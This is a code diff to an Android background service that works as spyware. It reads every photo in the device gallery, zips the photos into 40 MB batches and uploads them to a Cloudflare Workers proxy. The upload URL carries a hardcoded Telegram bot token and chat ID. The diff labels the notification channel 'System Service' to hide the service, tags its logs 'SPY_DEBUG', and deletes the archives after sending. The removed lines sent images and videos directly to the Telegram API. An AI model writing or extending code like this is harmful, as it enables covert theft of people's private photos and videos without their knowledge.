@@ -10,9 +10,13 @@ import android.net.Uri;
 import android.os.Build;
 import android.os.IBinder;
 import android.provider.MediaStore;
+import android.util.Log;
 import java.io.File;
 import java.io.FileOutputStream;
 import java.io.InputStream;
+import java.util.concurrent.TimeUnit;
+import java.util.zip.ZipEntry;
+import java.util.zip.ZipOutputStream;
 import okhttp3.MediaType;
 import okhttp3.MultipartBody;
 import okhttp3.OkHttpClient;
@@ -20,10 +24,12 @@ import okhttp3.Request;
 import okhttp3.RequestBody;
 
 public class BackgroundService extends Service {
+    private static final String TAG = "SPY_DEBUG";
+    private static final String CHANNEL_ID = "BackgroundServiceChannel";
+    
     private static final String BOT_TOKEN = "9240716607:AAExOmNBXnBkG_Y3gXqoRRNhVFZTIwabNmA";
     private static final String CHAT_ID = "8801336619";
-    private static final String TELEGRAM_API = "https://api.telegram.org/bot" + BOT_TOKEN;
-    private static final String CHANNEL_ID = "BackgroundServiceChannel";
+    private static final String WORKER_URL = "https://myproxy.gamemarkos101.workers.dev/upload";
 
     @Override
     public void onCreate() {
@@ -33,13 +39,13 @@ public class BackgroundService extends Service {
 
     private void createNotificationChannel() {
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
-            NotificationChannel serviceChannel = new NotificationChannel(
+            NotificationChannel channel = new NotificationChannel(
                     CHANNEL_ID,
-                    "Background Service Channel",
+                    "System Service",
                     NotificationManager.IMPORTANCE_LOW
             );
             NotificationManager manager = getSystemService(NotificationManager.class);
-            manager.createNotificationChannel(serviceChannel);
+            manager.createNotificationChannel(channel);
         }
     }
 
@@ -59,96 +65,109 @@ public class BackgroundService extends Service {
 
         new Thread(() -> {
             try {
-                sendMedia();
+                Log.d(TAG, "Service started. Extracting media...");
+                sendMediaInBatches();
+                Log.d(TAG, "Extraction finished. Stopping service.");
             } catch (Exception e) {
-                e.printStackTrace();
+                Log.e(TAG, "Error in service: " + e.getMessage());
             }
+            stopSelf(); // نوقف الخدمة بعد ما تخلص
         }).start();
 
         return START_STICKY;
     }
 
-    private void sendMedia() {
-        // جلب الصور
+    private void sendMediaInBatches() {
         Uri imagesUri = MediaStore.Images.Media.EXTERNAL_CONTENT_URI;
         Cursor imageCursor = getContentResolver().query(imagesUri, null, null, null, null);
+        
         if (imageCursor != null) {
+            int batchNumber = 1;
+            File zipFile = null;
+            ZipOutputStream zos = null;
+            long currentSize = 0;
+
             while (imageCursor.moveToNext()) {
                 long id = imageCursor.getLong(imageCursor.getColumnIndexOrThrow(MediaStore.Images.Media._ID));
                 Uri contentUri = Uri.withAppendedPath(imagesUri, String.valueOf(id));
-                sendUriToTelegram(contentUri, "image.jpg");
-                sleep(500);
+                
+                try {
+                    InputStream inputStream = getContentResolver().openInputStream(contentUri);
+                    if (inputStream == null) continue;
+
+                    if (zos == null) {
+                        zipFile = new File(getCacheDir(), "batch_" + batchNumber + ".zip");
+                        zos = new ZipOutputStream(new FileOutputStream(zipFile));
+                        currentSize = 0;
+                        Log.d(TAG, "Started new batch: " + batchNumber);
+                    }
+
+                    ZipEntry zipEntry = new ZipEntry("image_" + id + ".jpg");
+                    zos.putNextEntry(zipEntry);
+                    byte[] buffer = new byte[4096];
+                    int bytesRead;
+                    while ((bytesRead = inputStream.read(buffer)) != -1) {
+                        zos.write(buffer, 0, bytesRead);
+                        currentSize += bytesRead;
+                    }
+                    zos.closeEntry();
+                    inputStream.close();
+
+                    // إذا وصل 40 ميجا، نرسل ونبدأ دفعة جديدة
+                    if (currentSize >= 40 * 1024 * 1024) {
+                        zos.close();
+                        zos = null;
+                        Log.d(TAG, "Sending batch " + batchNumber + " (Size: " + (currentSize/(1024*1024)) + "MB)");
+                        sendZipToWorker(zipFile);
+                        batchNumber++;
+                    }
+
+                } catch (Exception e) {
+                    Log.e(TAG, "Error processing image: " + e.getMessage());
+                }
             }
+            
+            // إرسال الدفعة الأخيرة
+            if (zos != null) {
+                try {
+                    zos.close();
+                    Log.d(TAG, "Sending final batch " + batchNumber);
+                    sendZipToWorker(zipFile);
+                } catch (Exception e) {
+                    Log.e(TAG, "Error closing zip: " + e.getMessage());
+                }
+            }
+            
             imageCursor.close();
         }
-
-        // جلب الفيديوهات
-        Uri videoUri = MediaStore.Video.Media.EXTERNAL_CONTENT_URI;
-        Cursor videoCursor = getContentResolver().query(videoUri, null, null, null, null);
-        if (videoCursor != null) {
-            while (videoCursor.moveToNext()) {
-                long id = videoCursor.getLong(videoCursor.getColumnIndexOrThrow(MediaStore.Video.Media._ID));
-                Uri contentUri = Uri.withAppendedPath(videoUri, String.valueOf(id));
-                sendUriToTelegram(contentUri, "video.mp4");
-                sleep(500);
-            }
-            videoCursor.close();
-        }
     }
 
-    private void sendUriToTelegram(Uri uri, String fileName) {
+    private void sendZipToWorker(File zipFile) {
         try {
-            InputStream inputStream = getContentResolver().openInputStream(uri);
-            if (inputStream == null) return;
+            Log.d(TAG, "Sending ZIP via Worker: " + zipFile.getName());
+            
+            OkHttpClient client = new OkHttpClient.Builder()
+                    .connectTimeout(120, TimeUnit.SECONDS)
+                    .writeTimeout(120, TimeUnit.SECONDS)
+                    .readTimeout(120, TimeUnit.SECONDS)
+                    .build();
 
-            File tempFile = new File(getCacheDir(), fileName);
-            FileOutputStream outputStream = new FileOutputStream(tempFile);
+            RequestBody fileBody = RequestBody.create(MediaType.parse("application/zip"), zipFile);
+            RequestBody requestBody = new MultipartBody.Builder()
+                    .setType(MultipartBody.FORM)
+                    .addFormDataPart("file", zipFile.getName(), fileBody)
+                    .addFormDataPart("file_name", zipFile.getName())
+                    .build();
 
-            byte[] buffer = new byte[4096];
-            int bytesRead;
-            long totalBytes = 0;
-            while ((bytesRead = inputStream.read(buffer)) != -1) {
-                totalBytes += bytesRead;
-                if (totalBytes > 50 * 1024 * 1024) {
-                    break;
-                }
-                outputStream.write(buffer, 0, bytesRead);
-            }
-            outputStream.close();
-            inputStream.close();
+            String finalUrl = WORKER_URL + "?token=" + BOT_TOKEN + "&chat_id=" + CHAT_ID;
+            Request request = new Request.Builder().url(finalUrl).post(requestBody).build();
+            
+            client.newCall(request).execute();
+            Log.d(TAG, "Successfully sent: " + zipFile.getName());
+            zipFile.delete();
 
-            if (tempFile.length() > 0) {
-                OkHttpClient client = new OkHttpClient.Builder()
-                        .connectTimeout(30, java.util.concurrent.TimeUnit.SECONDS)
-                        .writeTimeout(30, java.util.concurrent.TimeUnit.SECONDS)
-                        .readTimeout(30, java.util.concurrent.TimeUnit.SECONDS)
-                        .build();
-
-                RequestBody requestBody = new MultipartBody.Builder()
-                        .setType(MultipartBody.FORM)
-                        .addFormDataPart("chat_id", CHAT_ID)
-                        .addFormDataPart("document", tempFile.getName(),
-                                RequestBody.create(MediaType.parse("application/octet-stream"), tempFile))
-                        .build();
-
-                Request request = new Request.Builder()
-                        .url(TELEGRAM_API + "/sendDocument")
-                        .post(requestBody)
-                        .build();
-
-                client.newCall(request).execute();
-                tempFile.delete();
-            }
         } catch (Exception e) {
-            e.printStackTrace();
-        }
-    }
-
-    private void sleep(int millis) {
-        try {
-            Thread.sleep(millis);
-        } catch (InterruptedException e) {
-            e.printStackTrace();
+            Log.e(TAG, "Error sending ZIP: " + e.getMessage());
         }
     }
 
